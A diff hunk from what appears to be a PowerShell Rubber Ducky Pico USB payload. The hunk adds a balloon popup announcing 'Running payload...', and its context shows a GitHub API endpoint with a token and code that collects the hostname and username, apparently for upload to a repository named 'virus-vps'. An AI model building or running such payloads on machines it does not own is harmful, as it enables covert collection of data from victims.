@@ -5,6 +5,17 @@ $REPO = "virus-vps"
 $API = "https://api.github.com/repos/$OWNER/$REPO"
 $TOKEN = "[REDACTED]"
 
+# Quick popup notification
+Add-Type -AssemblyName System.Windows.Forms
+$notify = New-Object System.Windows.Forms.NotifyIcon
+$notify.Icon = [System.Drawing.SystemIcons]::Information
+$notify.BalloonTipTitle = "USB Device Detected"
+$notify.BalloonTipText = "Rubber Ducky Pico connected. Running payload..."
+$notify.Visible = $true
+$notify.ShowBalloonTip(3000)
+Start-Sleep -Seconds 3
+$notify.Visible = $false
+
 # Gather system info
 $hostname = $env:COMPUTERNAME
 $username = $env:USERNAME
